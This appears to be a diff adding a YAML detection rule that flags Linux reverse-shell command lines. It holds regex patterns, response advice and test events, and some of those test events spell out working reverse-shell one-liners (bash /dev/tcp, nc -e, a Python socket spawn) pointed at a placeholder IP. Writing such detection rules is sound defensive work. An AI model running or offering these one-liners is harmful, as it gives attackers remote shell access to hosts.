@@ -1,0 +1,47 @@
+id: linux-reverse-shell
+name: Reverse shell command line
+description: >-
+  A command line matches well-known reverse shell one-liners: bash
+  /dev/tcp redirection, netcat/ncat with -e or a FIFO, socat exec, and
+  Python/Perl/PHP/Ruby socket + spawn patterns.
+severity: critical
+category: execution
+os: linux
+mitre: [T1059.004, T1071]
+tags: [reverse_shell]
+confidence: 0.85
+title: "Reverse shell started on {{host}} by {{process.user}}"
+summary: "{{process.cmdline}} (parent {{process.parent_name}})"
+potential_impact: >-
+  An attacker has interactive command execution on the host, typically after
+  exploiting a web application or service.
+recommended_response: >-
+  Isolate the host, identify the remote address in the command line and
+  block it, and find the parent process (web server, database, cron job) to
+  locate the exploited service.
+false_positives:
+  - Penetration tests and CTF exercises.
+detect:
+  match:
+    category: process
+    action: process_start
+    any:
+      - process.cmdline|regex: '/dev/(tcp|udp)/[0-9a-z.\-]+/[0-9]+'
+      - process.cmdline|regex: '\b(nc|ncat|netcat|nc\.traditional|busybox\s+nc)\b.*\s-(e|c)\s*(/bin/)?(ba|z|da)?sh\b'
+      - process.cmdline|regex: 'mkfifo\s+\S+.*\|\s*(/bin/)?(ba)?sh\s+-i.*\|\s*(nc|ncat|netcat|openssl)\b'
+      - process.cmdline|regex: '\bsocat\b.*\bexec:.*(ba)?sh\b.*\btcp'
+      - process.cmdline|regex: '\bsocat\b.*\btcp.*\bexec:.*(ba)?sh\b'
+      - process.cmdline|regex: '\b(python[0-9.]*|perl|ruby|php)\b.*socket.*(connect|fsockopen|tcpsocket).*(subprocess|pty\.spawn|/bin/(ba)?sh|exec|system)'
+tests:
+  - name: bash, nc and python variants
+    expect: 3
+    events:
+      - {category: process, action: process_start, process: {name: bash, parent_name: php-fpm, cmdline: "bash -c 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1'"}}
+      - {category: process, action: process_start, process: {name: nc, cmdline: "nc 203.0.113.66 4444 -e /bin/sh"}}
+      - {category: process, action: process_start, process: {name: python3, cmdline: "python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"203.0.113.66\",4444));os.dup2(s.fileno(),0);subprocess.call([\"/bin/sh\",\"-i\"])'"}}
+  - name: ordinary network tools
+    expect: 0
+    events:
+      - {category: process, action: process_start, process: {name: nc, cmdline: "nc -zv db01 5432"}}
+      - {category: process, action: process_start, process: {name: python3, cmdline: "python3 -m http.server 8000"}}
+      - {category: process, action: process_start, process: {name: bash, cmdline: "bash /opt/deploy.sh"}}
